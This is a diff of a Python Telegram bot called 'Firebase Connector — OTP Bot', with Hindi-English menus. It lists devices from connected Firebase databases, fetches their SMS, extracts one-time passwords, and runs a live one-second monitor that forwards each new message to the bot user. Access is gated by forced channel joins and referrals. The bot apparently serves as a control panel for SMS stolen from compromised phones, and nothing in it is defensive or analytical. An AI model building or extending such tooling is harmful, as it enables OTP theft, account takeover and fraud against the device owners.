+                        "⛔ 𝗠𝗢𝗡𝗜𝗧𝗢𝗥 𝗦𝗧𝗢𝗣𝗣𝗘𝗗\n\n"
+                        "⚠️ 𝗬𝗼𝘂𝗿 𝗮𝗰𝗰𝗲𝘀𝘀 𝗵𝗮𝘀 𝗯𝗲𝗲𝗻 𝗿𝗲𝘃𝗼𝗸𝗲𝗱.\n\n"
+                        "🔗 𝗥𝗲𝗷𝗼𝗶𝗻 𝗮𝗹𝗹 𝗰𝗵𝗮𝗻𝗻𝗲𝗹𝘀 𝗮𝗻𝗱 𝘀𝗲𝗻𝗱 /start"),
+                    parse_mode="HTML",
+                    reply_markup=connect_inline_kb())
+            except Exception as e:
+                logger.error(f"revoke-stop notify: {e}")
+    except asyncio.CancelledError:
+        raise
+    except Exception as e:
+        logger.error("[SMS MONITOR] crashed uid=%s err=%r", uid, e, exc_info=True)
+    finally:
+        try:
+            await session.close()
+        except Exception:
+            pass
+        current_state = sms_monitor_state.get(uid)
+        if current_state is state:
+            sms_monitor_state.pop(uid, None)
+            sms_monitor_tasks.pop(uid, None)
+
+
+def start_sms_monitor(bot, uid: int, chat_id: int, device_id: str,
+                       unlimited: bool = False, baseline_fingerprints=None,
+                       fb_url: str = ""):
+    stop_sms_monitor(uid)
+    task_token = object()
+    now = time.monotonic()
+    state = {
+        "device_id": device_id, "chat_id": chat_id,
+        "sent_message_ids": [], "bot": bot, "unlimited": unlimited,
+        "baseline_fingerprints": set(baseline_fingerprints or ()),
+        "fb_url": fb_url, "task_token": task_token,
+        "last_activity": now,
+    }
+    sms_monitor_state[uid] = state
+    task = asyncio.create_task(_sms_monitor_loop(
+        bot, uid, chat_id, device_id, unlimited=unlimited,
+        baseline_fingerprints=baseline_fingerprints,
+        fb_url=fb_url, task_token=task_token, state=state))
+    sms_monitor_tasks[uid] = task
+    logger.info("[SMS MONITOR] started uid=%s device=%s fb_url=%s baseline_count=%d",
+                uid, device_id, fb_url, len(baseline_fingerprints or ()))
+
+
+def _parse_prefixed(device_id: str):
+    if "|" in device_id:
+        parts = device_id.split("|", 1)
+        return parts[0], parts[1]
+    return "", device_id
+
+
+def _find_fb_url_by_tag(uid: int, tag: str) -> Optional[str]:
+    for url, t in global_fb_list:
+        if t == tag:
+            return url
+    sess = user_sessions.get(uid)
+    if sess:
+        for url, t in sess.get("fb_list", []):
+            if t == tag:
+                return url
+    return None
+
+
+# ============================================================
+# ADMIN CALLBACKS
+# ============================================================
+def _admin_only(uid: int) -> bool:
+    return uid in ADMIN_IDS
+
+
+async def _admin_show_firebases(q):
+    text = _build_admin_fb_text()
+    await q.edit_message_text(text, parse_mode="Markdown",
+                              reply_markup=admin_firebases_kb())
+    await _start_admin_panel_live_task(
+        q.bot, q.from_user.id, q.message.chat_id, q.message.message_id)
+
+
+async def admin_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    global global_fb_list, maintenance_mode, captcha_enabled, _last_refresh_time
+    q = update.callback_query
+    uid = q.from_user.id
+    if not _admin_only(uid):
+        await q.answer("Admin only.", show_alert=True)
+        return
+    await q.answer()
+    data = q.data
+
+    if not (data == "admin_manage_fb"
+            or data.startswith("admin_fb_refresh:")
+            or data.startswith("admin_fb_info:")
+            or data.startswith("admin_fb_delete:")):
+        _stop_admin_panel_live_task(uid)
+
+    # ---------- GIFT ACCESS MENU ----------
+    if data == "admin_gift_access":
+        await q.edit_message_text(
+            "🎁 *Gift Access*\n\n"
+            "Kaise gift karna hai?\n\n"
+            "👤 *Single User* — ek user ko hours ke hisaab se access do\n"
+            "👥 *All Users* — sabhi users ko same hours do\n\n"
+            "Neeche se option chuno:",
+            parse_mode="Markdown", reply_markup=admin_gift_kb())
+        return
+
+    if data == "admin_gift_single":
+        context.user_data["admin_action"] = "gift_single"
+        await q.edit_message_text(
+            "👤 *Gift Single User*\n\n"
+            "Format bhejein:\n"
+            "`<user_id> <hours>`\n\n"
+            "Example:\n"
+            "`123456789 5`\n\n"
+            "Iska matlab: user 123456789 ko 5 ghante ka access.\n\n"
+            "📌 *Hours float bhi ho sakte hain* (e.g. `0.5` = 30 min)",
+            parse_mode="Markdown", reply_markup=admin_gift_kb())
+        return
+
+    if data == "admin_gift_all":
+        context.user_data["admin_action"] = "gift_all"
+        await q.edit_message_text(
+            "👥 *Gift All Users*\n\n"
+            f"Sirf hours likh kar bhejein.\n"
+            f"Total users: `{len(known_users)}`\n\n"
+            "Example:\n"
+            "`5`\n\n"
+            "Iska matlab: sabhi users ko 5 ghante ka access.\n\n"
+            "📌 *Hours float bhi ho sakte hain* (e.g. `0.5` = 30 min)",
+            parse_mode="Markdown", reply_markup=admin_gift_kb())
+        return
+
+    if data == "admin_toggle_maintenance":
+        maintenance_mode = not maintenance_mode
+        _save_maintenance_mode()
+        notice = (_bold_blockquote("🛠️ 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗡 ⚙️")
+                  if maintenance_mode
+                  else _bold_blockquote("✅ 𝗕𝗢𝗧 𝗠𝗔𝗜𝗡𝗧𝗘𝗡𝗔𝗡𝗖𝗘 𝗠𝗢𝗗𝗘 𝗢𝗙𝗙"))
+        sent = failed = 0
+        for target_uid in list(known_users):
+            try:
+                await context.bot.send_message(chat_id=target_uid,
+                                                text=notice, parse_mode="HTML")
+                sent += 1
+            except Exception as exc:
+                failed += 1
+                logger.info("maintenance notice failed for %s: %s", target_uid, exc)
+        await q.edit_message_text(
+            f"{notice}\n\n📨 Sent: {sent}\n❌ Failed: {failed}",
+            parse_mode="HTML", reply_markup=admin_panel_kb())
+        return
+
+    if data == "admin_toggle_captcha":
+        captcha_enabled = not captcha_enabled
+        _save_captcha_enabled()
+        await q.edit_message_text(
+            f"🔐 Captcha: {'ON' if captcha_enabled else 'OFF'}",
+            reply_markup=admin_panel_kb())
+        return
+
+    if data == "admin_back":
+        context.user_data.pop("admin_action", None)
+        await q.edit_message_text(
+            "🛠 *Admin Panel*\n\nSelect an action:",
+            parse_mode="Markdown", reply_markup=admin_panel_kb())
+        return
+
+    if data == "admin_stats":
+        await q.edit_message_text(
+            "📊 *Bot Statistics*\n\n"
+            f"👥 Total users: `{len(known_users)}`\n"
+            f"🔗 Firebases: `{len(global_fb_list)}`\n"
+            f"🔗 Force-join channels: `{len(REQUIRED_CHANNELS)}`\n"
+            f"💾 Active sessions: `{len(user_sessions)}`\n"
+            f"📨 Active SMS monitors: `{len(sms_monitor_tasks)}`\n"
+            f"🔐 Captcha: `{'ON' if captcha_enabled else 'OFF'}`",
+            parse_mode="Markdown", reply_markup=admin_back_kb())
+        return
+
+    if data == "admin_add_firebase":
+        if len(global_fb_list) >= MAX_FIREBASES:
+            await q.answer(f"Max {MAX_FIREBASES} Firebase allowed.", show_alert=True)
+            return
+        context.user_data["admin_action"] = "add_firebase"
+        await q.edit_message_text(
+            "➕ *Add Firebase*\n\n"
+            "Firebase Realtime Database URL bhejein.\n"
+            "Example: `https://xxx-default-rtdb.firebaseio.com`",
+            parse_mode="Markdown", reply_markup=admin_back_kb())
+        return
+
+    if data == "admin_manage_fb":
+        await _admin_show_firebases(q)
+        return
+
+    if data.startswith("admin_fb_refresh:"):
+        try:
+            idx = int(data.split(":", 1)[1])
+            if idx < 0 or idx >= len(global_fb_list):
+                await q.answer("Invalid Firebase.", show_alert=True)
+                return
+            url, tag = global_fb_list[idx]
+            await q.edit_message_text(f"⏳ Refreshing `{tag}`...")
+            await refresh_global_device_cache()
+            _last_refresh_time = time.monotonic()
+            text = _build_admin_fb_text()
+            await q.edit_message_text(text, parse_mode="Markdown",
+                                      reply_markup=admin_firebases_kb())
+            await _start_admin_panel_live_task(
+                context.bot, uid, q.message.chat_id, q.message.message_id)
+        except Exception as e:
+            logger.error("admin_fb_refresh: %s", e)
+            await q.edit_message_text("❌ Refresh failed.",
+                                      reply_markup=admin_firebases_kb())
+        return
+
+    if data.startswith("admin_fb_delete:"):
+        try:
+            idx = int(data.split(":", 1)[1])
+            if idx < 0 or idx >= len(global_fb_list):
+                await q.answer("Invalid Firebase.", show_alert=True)
+                return
+            removed = global_fb_list.pop(idx)
+            _retag_global_firebases()
+            _save_global_firebases()
+            await q.edit_message_text(
+                f"🗑 *Deleted*\n\nRemoved: `{removed[1]}`\n"
+                f"Remaining: {len(global_fb_list)}/{MAX_FIREBASES}",
+                parse_mode="Markdown", reply_markup=admin_firebases_kb())
+        except Exception as e:
+            logger.error("admin_fb_delete: %s", e)
+            await q.answer("Delete failed.", show_alert=True)
+        return
+
+    if data.startswith("admin_fb_info:"):
+        try:
+            idx = int(data.split(":", 1)[1])
+            if idx < 0 or idx >= len(global_fb_list):
+                await q.answer("Invalid Firebase.", show_alert=True)
+                return
+            url, tag = global_fb_list[idx]
+            per_fb = global_device_cache.get("per_fb", {}) or {}
+            counts = per_fb.get(tag) or {}
+            online = int(counts.get("online", 0))
+            offline = int(counts.get("offline", 0))
+            await q.edit_message_text(
+                f"📋 *{tag}*\n\n"
+                f"🟢 Online: `{online}`\n🔴 Offline: `{offline}`\n"
+                f"📊 Total: `{online + offline}`\n"
+                f"🕒 `{global_device_cache.get('updated_at', '')}`",
+                parse_mode="Markdown", reply_markup=admin_firebases_kb())
+        except Exception as e:
+            logger.error("admin_fb_info: %s", e)
+            await q.answer("Load failed.", show_alert=True)
+        return
+
+    if data == "admin_channels":
+        if REQUIRED_CHANNELS:
+            lines = ["📋 *Force-Join Channels*\n"]
+            for i, channel in enumerate(REQUIRED_CHANNELS, 1):
+                lines.append(f"{i}. `{channel.get('label', channel.get('id'))}`")
+            text = "\n".join(lines)
+        else:
+            text = "📋 *Force-Join Channels*\n\nNo channels configured."
+        await q.edit_message_text(text, parse_mode="Markdown",
+                                  reply_markup=admin_channels_kb())
+        return
+
+    if data == "admin_add_channel":
+        context.user_data["admin_action"] = "add_channel"
+        await q.edit_message_text(
+            "➕ *Add Force-Join Channel*\n\n"
+            "Channel username bhejein, example: `@mychannel`\n"
+            "Bot ko us channel ka administrator hona chahiye.",
+            parse_mode="Markdown", reply_markup=admin_back_kb())
+        return
+
+    if data == "admin_broadcast":
+        context.user_data["admin_action"] = "broadcast"
+        await q.edit_message_text(
+            "📢 *Broadcast*\n\n"
+            "Broadcast message bhejein. Sabhi users ko send hoga.",
+            parse_mode="Markdown", reply_markup=admin_back_kb())
+        return
+
+    if data.startswith("admin_remove_channel:"):
+        try:
+            index = int(data.split(":", 1)[1])
+            removed = REQUIRED_CHANNELS.pop(index)
+            _save_required_channels()
+            await q.edit_message_text(
+                f"✅ Removed: `{removed.get('label', removed.get('id'))}`",
+                parse_mode="Markdown", reply_markup=admin_channels_kb())
+        except (ValueError, IndexError):
+            await q.answer("Invalid channel.", show_alert=True)
+        return
+
+
+# ============================================================
+# SMS VIEW
+# ============================================================
+async def _show_sms_safe(q, info: dict, device_id: str, updated_at: Optional[str] = None):
+    """Fetch and display last N SMS for a device."""
+    fb_url = info.get("fb_url", "")
+    real_cid = info.get("real_cid", device_id)
+    tag = info.get("fb_tag", "?")
+
+    if not fb_url:
+        parsed_tag, parsed_cid = _parse_prefixed(device_id)
+        fb_url = _find_fb_url_by_tag(q.from_user.id, parsed_tag)
+        if not fb_url:
+            await _safe_edit_callback_message(
+                q,
+                "❌ *Device info missing.*\n\nPlease tap REFRESH.",
+                parse_mode="Markdown",
+                reply_markup=InlineKeyboardMarkup([
+                    [InlineKeyboardButton("🔄 REFRESH", callback_data="scan_active")],
+                    [InlineKeyboardButton("🎲 GENERATE AGAIN", callback_data="generate_number")],
+                ]))
+            return
+        real_cid = parsed_cid
+        tag = parsed_tag
+
+    try:
+        await _safe_edit_callback_message(q, "⏳ Fetching SMS...")
+    except Exception:
+        pass
+
+    pairs = await fetch_last_sms(fb_url, real_cid, limit=FB_MESSAGES_LIMIT)
+
+    if not pairs:
+        await _safe_edit_callback_message(
+            q,
+            f"📭 *No SMS records found.*\n\n"
+            f"🌐 Firebase: `{tag}`\n"
+            f"📱 Device: `{real_cid}`",
+            parse_mode="Markdown",
+            reply_markup=sms_view_kb(device_id))
+        return
+
+    lines = [f"📩 LAST {len(pairs)} SMS", "",
+             "━━━━━━━━━━━━━━━━━━━━━━━",
+             f"🌐 Firebase: {tag}",
+             f"📱 Device: {real_cid}",
+             "━━━━━━━━━━━━━━━━━━━━━━━"]
+    circled_numbers = ("①", "②", "③", "④", "⑤")
+    for i, (ts_key, m) in enumerate(pairs, 1):
+        sender = _extract_msg_sender(m)
+        body = _extract_msg_body(m)
+        when = _extract_msg_time(m, ts_key)
+        otp = _extract_otp(body)
+        number = _extract_number(sender)
+        if not body:
+            body = "(no body)"
+        number_label = circled_numbers[i - 1] if i <= len(circled_numbers) else f"{i}."
+        
+        # Add separator between SMS
+        if i > 1:
+            lines.append("━━━━━━━━━━━━━━━━━━━━━━━")
+        
+        lines.extend(["",
+                      f"{number_label} ᴅᴇᴠɪᴄᴇ ɴᴀᴍᴇ: {sender}",
+                      f"⏱️ ᴛɪᴍᴇ: {when}",
+                      "〰️〰️〰️〰️〰️〰️〰️〰️〰️〰️",
+                      f"{_otp_short_message(sender, body)}"])
+        if otp:
+            lines.append(f"🔑 ᴏᴛᴘ: `{otp}`")
+    if updated_at:
+        lines.extend(["",
+                      "━━━━━━━━━━━━━━━━━━━━━━━",
+                      "𝗨𝗽𝗱𝗮𝘁𝗲𝗱",
+                      "━━━━━━━━━━━━━━━━━━━━━━━"])
+    text = "\n".join(lines)
+    
+    # Send all SMS in single message (no separate chats)
+    if len(text) > 3800:
+        # If too long, split but keep in one message with ... continuation
+        text = text[:3800] + "\n\n... (truncated - too many SMS)"
+    
+    await _safe_edit_callback_message(
+        q, text, parse_mode="Markdown",
+        reply_markup=sms_view_kb(device_id))
+
+
+# ============================================================
+# MENU CALLBACK
+# ============================================================
+async def menu_callback(update: Update, context: ContextTypes.DEFAULT_TYPE):
+    q = update.callback_query
+    await q.answer()
+
+    if q.data == "force_verify":
+        await force_verify_callback(update, context)
+        return
+
+    if not await _require_access(update, context, edit_target=q.message):
+        uid_check = q.from_user.id
+        if uid_check in sms_monitor_state and uid_check not in ADMIN_IDS:
+            stop_sms_monitor(uid_check)
+        return
+
+    uid = q.from_user.id
+    touch_sms_monitor(uid)
+
+    data = q.data
+    sess = user_sessions.get(uid)
+
+    if not sess:
+        await q.edit_message_text(
+            "⚠️ Session expired.\n\nSend /start again.",
+            reply_markup=connect_inline_kb())
+        return
+
+    if data == "manage_firebase":
+        context.user_data["awaiting_url"] = False
+        sess["awaiting_fb_add"] = False
+        await q.edit_message_text(
+            f"🔗 *Manage Firebase*\n\n"
+            f"Connected: {len(sess.get('fb_list', []))}/{MAX_FIREBASES}\n"
+            f"Choose an action:",
+            parse_mode="Markdown", reply_markup=manage_fb_kb(uid))
+        return
+
+    if data == "menu_back":
+        stop_sms_monitor(uid)
+        context.user_data["awaiting_url"] = False
+        sess["awaiting_fb_add"] = False
+        if not sess.get("fb_list"):
+            await q.edit_message_text("Hii 👋\n\nWelcome to Firebase Connector",
+                                      reply_markup=connect_inline_kb())
+            return
+        await q.edit_message_text(
+            f"🔗 *Connected Firebase*\n\n"
+            f"📊 Total: {len(sess['fb_list'])}/{MAX_FIREBASES}\n\n"
+            "Tap a Firebase to fetch online devices.",
+            parse_mode="Markdown", reply_markup=manage_fb_kb(uid))
+        return
+
+    if data == "scan_active":
+        stop_sms_monitor(uid)
+        await q.edit_message_text("⏳ Scanning online devices...")
+        await scan_and_show(update, context, edit_target=q.message)
+        return
+
+    if data == "device_list":
+        # Don't stop monitor - show current device info
+        uid = q.from_user.id
+        touch_sms_monitor(uid)  # Keep monitor active
+        
+        current_device = sess.get("current_device")
+        if current_device:
+            # Show current device info
+            await _show_device_view(q, sess, current_device)
+        else:
+            # No current device, show device list
+            if not sess.get("devices"):
+                await q.answer("No cached scan. Refreshing...", show_alert=False)
+                await scan_and_show(update, context, edit_target=q.message)
+                return
+            if len(sess.get("devices", {})) <= 1:
+                await q.edit_message_text("⏳ Scanning online devices...")
+                await scan_and_show(update, context, edit_target=q.message)
+                return
+            await _show_cached_device_list(q, sess)
+        return
+
+    if data.startswith("scan_fb:"):
+        stop_sms_monitor(uid)
+        try:
+            idx = int(data.split(":", 1)[1])
+            if idx < 0 or idx >= len(sess.get("fb_list", [])):
+                await q.answer("Invalid Firebase.", show_alert=True)
+                return
+            await q.edit_message_text("⏳ Scanning this Firebase...")
+            await scan_and_show(update, context, edit_target=q.message, fb_idx=idx)
+        except Exception as e:
+            logger.error(f"scan firebase: {e}")
+            await q.edit_message_text("❌ Scan failed. Please try again.")
+        return
+
+    if data.startswith("delete_fb:"):
+        try:
+            idx = int(data.split(":", 1)[1])
+            fb_list = sess.get("fb_list", [])
+            if idx < 0 or idx >= len(fb_list):
+                await q.answer("Invalid Firebase.", show_alert=True)
+                return
+            removed = fb_list.pop(idx)
+            fb_list = [(url, f"FB{i+1}") for i, (url, _) in enumerate(fb_list)]
+            sess["fb_list"] = fb_list
+            sess["active_fb_idx"] = min(sess.get("active_fb_idx", 0),
+                                          max(0, len(fb_list) - 1))
+            sess["devices"] = {}
+            stop_sms_monitor(uid)
+            await q.edit_message_text(
+                f"🗑️ *Firebase Deleted*\n\n"
+                f"Removed: `{removed[1]}`\n"
+                f"Remaining: {len(fb_list)}/{MAX_FIREBASES}",
+                parse_mode="Markdown",
+                reply_markup=manage_fb_kb(uid) if fb_list else connect_inline_kb())
+        except Exception as e:
+            logger.error(f"delete firebase: {e}")
+            await q.edit_message_text("❌ Delete failed.")
+        return
+
+    if data.startswith("fbnoop:"):
+        try:
+            idx = int(data.split(":", 1)[1])
+            fb_list = sess.get("fb_list", [])
+            if 0 <= idx < len(fb_list):
+                sess["active_fb_idx"] = idx
+                await q.answer(f"Opening {fb_list[idx][1]}...")
+                await q.edit_message_text(
+                    f"⏳ Scanning {fb_list[idx][1]} for online devices...",
+                    parse_mode="Markdown")
+                await scan_and_show(update, context, edit_target=q.message, fb_idx=idx)
+            else:
+                await q.answer("Invalid Firebase.", show_alert=True)
+        except Exception as e:
+            logger.error(f"open firebase: {e}")
+            await q.answer("Firebase scan failed.", show_alert=True)
+        return
+
+    if data == "noop":
+        await q.answer(f"Page {sess.get('device_page', 0)+1}")
+        return
+
+    if data.startswith("devpage:"):
+        try:
+            page = int(data.split(":", 1)[1])
+            devices = sess.get("devices", {})
+            items = list(devices.items())[:80]
+            total_pages = max(1, (len(items) + DEVICES_PER_PAGE - 1) // DEVICES_PER_PAGE)
+            if page < 0 or page >= total_pages:
+                await q.answer("Invalid page.", show_alert=True)
+                return
+            sess["device_page"] = page
+            await _show_cached_device_list(q, sess)
+        except Exception as e:
+            logger.error(f"device page: {e}")
+            await q.answer("Page change failed.", show_alert=True)
+        return
+
+    if data.startswith("dev:"):
+        device_id = data.split(":", 1)[1]
+        await _show_device_view(q, sess, device_id)
+        return
+
+    if data.startswith("sms_refresh:") or data.startswith("sms:"):
+        device_id = data.split(":", 1)[1]
+        info = sess.get("devices", {}).get(device_id, {})
+        if not info:
+            parsed_tag, parsed_cid = _parse_prefixed(device_id)
+            fb_url = _find_fb_url_by_tag(uid, parsed_tag)
+            if fb_url:
+                info = {
+                    "fb_url": fb_url,
+                    "fb_tag": parsed_tag,
+                    "real_cid": parsed_cid,
+                    "phone": "",
+                    "online": True,
+                    "raw": {},
+                }
+                sess.setdefault("devices", {})[device_id] = info
+            else:
+                await q.answer("Device not found. Please REFRESH.", show_alert=True)
+                return
+        if data.startswith("sms_refresh:"):
+            sess.setdefault("sms_last_updated", {})[device_id] = datetime.now().strftime("%I:%M %p")
+        updated_at = sess.get("sms_last_updated", {}).get(device_id)
+        await _show_sms_safe(q, info, device_id, updated_at=updated_at)
+        return
+
+    if data.startswith("smsmon_stop:"):
+        stop_sms_monitor(uid)
+        device_id = data.split(':', 1)[1]
+        await _show_device_view(q, sess, device_id)
+        return
+
+    if data.startswith("smsmon:"):
+        device_id = data.split(":", 1)[1]
+        info = sess.get("devices", {}).get(device_id, {})
+        if not info:
+            parsed_tag, parsed_cid = _parse_prefixed(device_id)
+            fb_url = _find_fb_url_by_tag(uid, parsed_tag)
+            if fb_url:
+                info = {
+                    "fb_url": fb_url,
+                    "fb_tag": parsed_tag,
+                    "real_cid": parsed_cid,
+                    "phone": "",
+                    "online": True,
+                    "raw": {},
+                }
+                sess.setdefault("devices", {})[device_id] = info
+            else:
+                await q.answer("Device not found.", show_alert=True)
+                return
+        phone = info.get("phone") or "N/A"
+        stop_sms_monitor(uid)
+        baseline_fingerprints = set()
+        try:
+            baseline_pairs = await fetch_last_sms(
+                info.get("fb_url", ""), info.get("real_cid", device_id), limit=50)
+            baseline_fingerprints = {
+                _msg_fingerprint(key, message) for key, message in baseline_pairs}
+        except Exception as exc:
+            logger.warning("manual SMS baseline unavailable: %s", exc)
+        start_sms_monitor(
+            context.bot, uid, q.message.chat_id, device_id,
+            baseline_fingerprints=baseline_fingerprints,
+            fb_url=info.get("fb_url", ""))
+        await q.edit_message_text(
+            "📨 *SMS Monitor Started*\n\n"
+            f"📱 *Device:* `{info.get('real_cid', device_id)}`\n"
+            f"📞 *Number:* `{phone}`\n\n"
+            "⏱️ *Duration:* 5 minutes\n"
+            "⚡ *Speed:* 1 sec polling\n\n"
+            "🔔 Har naya SMS turant yahan forward hoga.",
+            parse_mode="Markdown",
+            reply_markup=sms_monitor_kb(device_id))
+        state = sms_monitor_state.get(uid)
+        if state is not None:
+            state["monitor_message_id"] = q.message.message_id
+        return
+
+
+# ============================================================
+# SCAN HELPER
+# ============================================================
+async def scan_and_show(update, context, edit_target=None, fb_idx=None):
+    uid = update.effective_user.id
+    sess = user_sessions.get(uid)
+    if not sess or not sess.get("fb_list"):
+        if edit_target:
+            await edit_target.edit_text("⚠️ No Firebase connected. Send /start.")
+        return
+    if fb_idx is not None:
+        sess["active_fb_idx"] = fb_idx
+    prefetched = sess.pop("prefetched", {})
+    devices_task = fetch_devices_all_firebases(
+        sess["fb_list"], only_online=True, prefetched=prefetched)
+    counts_task = fetch_counts_all_firebases(
+        sess["fb_list"], prefetched=prefetched)
+    devices, (online_count, offline_count, per_fb) = await asyncio.gather(
+        devices_task, counts_task)
+    online_count = len(devices)
+    total_count = online_count + offline_count
+    sess["devices"] = devices
+    sess["mode"] = "online"
+    sess["device_page"] = 0
+    sess["online_count"] = online_count
+    sess["offline_count"] = offline_count
+    sess["total_count"] = total_count
+    text = (f"📞 *DEVICES INFO*\n\n"
+            f"🟢 ONLINE : {online_count}\n"
+            f"🔴 OFFLINE : {offline_count}\n"
+            f"📊 TOTAL : {total_count}\n"
+            f"🔗 Firebase: {len(sess['fb_list'])}\n\n"
+            "Tap a device below.")
+    markup = (device_list_kb(devices, mode="online", page=0)
+              if devices else firebase_connected_kb(uid))
+    if edit_target:
+        await edit_target.edit_text(text, parse_mode="Markdown", reply_markup=markup)
+    else:
+        await update.effective_message.reply_text(
+            text, parse_mode="Markdown", reply_markup=markup)
+
+
+# ============================================================
+# MAINTENANCE LOOP
+# ============================================================
+async def _maintenance_loop(bot):
+    loop_count = 0
+    while True:
+        try:
+            await asyncio.sleep(ACCESS_CHECK_INTERVAL)
+            loop_count += 1
+            if loop_count % max(1, CLEANUP_INTERVAL // ACCESS_CHECK_INTERVAL) == 0:
+                gc.collect()
+            for uid, task in list(sms_monitor_tasks.items()):
+                if task.done():
+                    sms_monitor_tasks.pop(uid, None)
+            for uid, task in list(admin_panel_live_tasks.items()):
+                if task.done():
+                    admin_panel_live_tasks.pop(uid, None)
+
+            now = time.time()
+            for uid in list(sms_monitor_state.keys()):
+                if uid in ADMIN_IDS:
+                    continue
+                if not has_access(uid):
+                    logger.info("[MONITOR] auto-stop uid=%s reason=access_expired", uid)
+                    stop_sms_monitor(uid)
+                    try:
+                        await bot.send_message(
+                            chat_id=uid,
+                            text=_bold_blockquote(
+                                "⛔ 𝗠𝗢𝗡𝗜𝗧𝗢𝗥 𝗦𝗧𝗢𝗣𝗣𝗘𝗗\n\n"
+                                "⚠️ 𝗬𝗼𝘂𝗿 𝗮𝗰𝗰𝗲𝘀𝘀 𝗵𝗮𝘀 𝗲𝘅𝗽𝗶𝗿𝗲𝗱.\n\n"
+                                "🔗 𝗥𝗲𝗳𝗲𝗿 𝗳𝗿𝗶𝗲𝗻𝗱𝘀 𝘁𝗼 𝗴𝗲𝘁 𝗺𝗼𝗿𝗲 𝗮𝗰𝗰𝗲𝘀𝘀.\n"
+                                "📌 𝗦𝗲𝗻𝗱 /start 𝘁𝗼 𝗿𝗲𝘀𝘁𝗮𝗿𝘁."),
+                            parse_mode="HTML",
+                            reply_markup=connect_inline_kb())
+                    except Exception as exc:
+                        logger.info("could not notify revoked monitor %s: %s", uid, exc)
+
+            if REQUIRED_CHANNELS:
+                for uid in list(known_users):
+                    joined, missing = await _check_required_channels(bot, uid)
+                    previous = user_access_state.get(uid)
+                    user_access_state[uid] = joined
+                    if previous is True and not joined:
+                        verified_access_users.discard(uid)
+                        if uid in sms_monitor_state and uid not in ADMIN_IDS:
+                            logger.info("[MONITOR] auto-stop uid=%s reason=channel_leave", uid)
+                            stop_sms_monitor(uid)
+                        referrer_id = await check_referred_user_left(uid)
+                        if referrer_id:
+                            try:
+                                await bot.send_message(
+                                    chat_id=referrer_id,
+                                    text=_bold_blockquote(
+                                        "⚠️ 𝗔𝗖𝗖𝗘𝗦𝗦 𝗥𝗘𝗩𝗢𝗞𝗘𝗗\n\n"
+                                        "👤 𝗔 𝗿𝗲𝗳𝗲𝗿𝗿𝗲𝗱 𝘂𝘀𝗲𝗿 𝗹𝗲𝗳𝘁 𝘁𝗵𝗲 𝗰𝗵𝗮𝗻𝗻𝗲𝗹\n\n"
+                                        "📌 𝗥𝗲𝗮𝘀𝗼𝗻 : Channel Leave\n\n"
+                                        "🎁 𝗥𝗘𝗙𝗘𝗥 𝗔𝗚𝗔𝗜𝗡 𝗧𝗢 𝗚𝗘𝗧 𝗔𝗖𝗖𝗘𝗦𝗦"),
+                                    parse_mode="HTML")
+                            except Exception as exc:
+                                logger.info(
+                                    "could not notify referrer %s: %s", referrer_id, exc)
+                            if referrer_id in sms_monitor_state and referrer_id not in ADMIN_IDS:
+                                logger.info(
+                                    "[MONITOR] auto-stop referrer uid=%s reason=referral_revoked",
+                                    referrer_id)
+                                stop_sms_monitor(referrer_id)
+                        try:
+                            await bot.send_message(
+                                chat_id=uid,
+                                text=_bold_blockquote(
+                                    "⚠️ 𝗔𝗖𝗖𝗘𝗦𝗦 𝗥𝗘𝗦𝗧𝗥𝗜𝗖𝗧𝗘𝗗\n\n"
+                                    "📌 𝗥𝗲𝗮𝘀𝗼𝗻 : Channel Leave\n\n"
+                                    "🔗 𝗥𝗲𝗷𝗼𝗶𝗻 𝗮𝗹𝗹 𝗰𝗵𝗮𝗻𝗻𝗲𝗹𝘀 𝘁𝗼 𝗰𝗼𝗻𝘁𝗶𝗻𝘂𝗲."),
+                                parse_mode="HTML",
+                                reply_markup=_force_join_kb())
+                            logger.info("access restricted uid=%s (channel leave)", uid)
+                        except Exception as exc:
+                            logger.info("could not notify restricted %s: %s", uid, exc)
+        except asyncio.CancelledError:
+            raise
+        except Exception as e:
+            logger.error(f"maintenance: {e}")
+
+
+# ============================================================
+# SHUTDOWN
+# ============================================================
+async def _post_stop(app):
+    for task in list(sms_monitor_tasks.values()):
+        if not task.done():
+            task.cancel()
+    if sms_monitor_tasks:
+        await asyncio.gather(*sms_monitor_tasks.values(), return_exceptions=True)
+    sms_monitor_tasks.clear()
+    sms_monitor_state.clear()
+    for task in list(admin_panel_live_tasks.values()):
+        if not task.done():
+            task.cancel()
+    if admin_panel_live_tasks:
+        await asyncio.gather(*admin_panel_live_tasks.values(), return_exceptions=True)
+    admin_panel_live_tasks.clear()
+    logger.info("Monitor loops cancelled.")
+
+
+async def _telegram_error_handler(update: object, context: ContextTypes.DEFAULT_TYPE):
+    error = context.error
+    logger.error(
+        "telegram handler error update=%s: %s",
+        type(update).__name__, error,
+        exc_info=(type(error), error, error.__traceback__) if error else None)
+
+
+# ============================================================
+# MAIN
+# ============================================================
 def main():
-    if not BOT_TOKEN:
-        logger.error("❌ BOT_TOKEN not set!"); return
-    logger.info("🚀 ZONEX x OTP BOT TOKEN v4.7 starting...")
-    logger.info(f"👑 Admins: {ADMIN_IDS}")
-    logger.info(f"📢 Channels: {CHANNELS}")
-    logger.info(f"🔥 Firebase Project: {FS_PROJECT}")
-    logger.info(f"🔑 API Key: {GAPI_KEY[:15]}..." if GAPI_KEY else "❌ API Key NOT SET!")
+    global bot_instance
+    print("=" * 60)
+    print("  Firebase Connector — OTP Bot FINAL")
+    print(f"  Max Firebases: {MAX_FIREBASES}")
+    print(f"  Global FBs: {len(global_fb_list)}")
+    print(f"  Force-join: {len(REQUIRED_CHANNELS)}")
+    print(f"  Captcha: {'ON' if captcha_enabled else 'OFF'}")
+    print(f"  Referral: 1 refer = {REFERRAL_HOURS} hours")
+    print(f"  SMS Monitor idle timeout: {SMS_MONITOR_IDLE_TIMEOUT // 60} minutes")
+    print("=" * 60)
 
-    app = Application.builder().token(BOT_TOKEN).post_init(_on_startup).concurrent_updates(True).build()
+    app = Application.builder().token(BOT_TOKEN).build()
+    bot_instance = app.bot
 
-    conv = ConversationHandler(
-        entry_points=[CommandHandler("start", cmd_start)],
-        states={
-            WAIT_KEY: [MessageHandler(filters.TEXT & ~filters.COMMAND, handle_key_entry)],
-        },
-        fallbacks=[CommandHandler("start", cmd_start)],
-        per_message=False,
-    )
-    app.add_handler(conv)
-    app.add_handler(CommandHandler("skip", cmd_skip))
-    app.add_handler(CallbackQueryHandler(button))
